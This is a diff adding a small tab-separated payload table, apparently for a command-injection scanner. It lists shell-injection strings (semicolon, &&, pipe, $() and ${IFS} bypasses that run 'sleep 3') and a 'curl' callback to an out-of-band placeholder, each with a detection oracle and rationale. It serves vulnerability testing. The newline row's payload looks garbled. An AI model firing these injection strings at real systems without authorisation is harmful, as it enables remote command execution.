@@ -1,0 +1,8 @@
+id	applies	depth	risk	payload	oracle	oracle_arg	why
+semicolon	CmdExec	standard	critical	127.0.0.1; sleep 3	time_delay	3000	semicolon separator, the POSIX shell default
+logical-and	CmdExec	deep	critical	127.0.0.1 && sleep 3	time_delay	3000	reaches a shell or wrapper that rejects ';'
+pipe	CmdExec	deep	critical	127.0.0.1 | sleep 3	time_delay	3000	for a parameter handed to a command whose stdout is consumed
+command-substitution	CmdExec	deep	critical	$(sleep 3) 127.0.0.1	time_delay	3000	substitution in argument position, no separator character needed at all
+newline-separator	CmdExec	deep	high	127.0.0.1%sleep 3	time_delay	3000	literal LF sent, for a validator that whitelists every metacharacter except newline
+ifs-space	CmdExec	deep	high	127.0.0.1${IFS}sleep${IFS}3	time_delay	3000	space blacklist bypass: ${IFS} expands to a field separator
+oast-subcommand	CmdExec	deep	critical	127.0.0.1; curl {{OAST_URL}}	oast_placeholder	{{OAST_URL}}	out-of-band: a callback proves the shell ran the sub-command, which no timing window can show on a loaded target
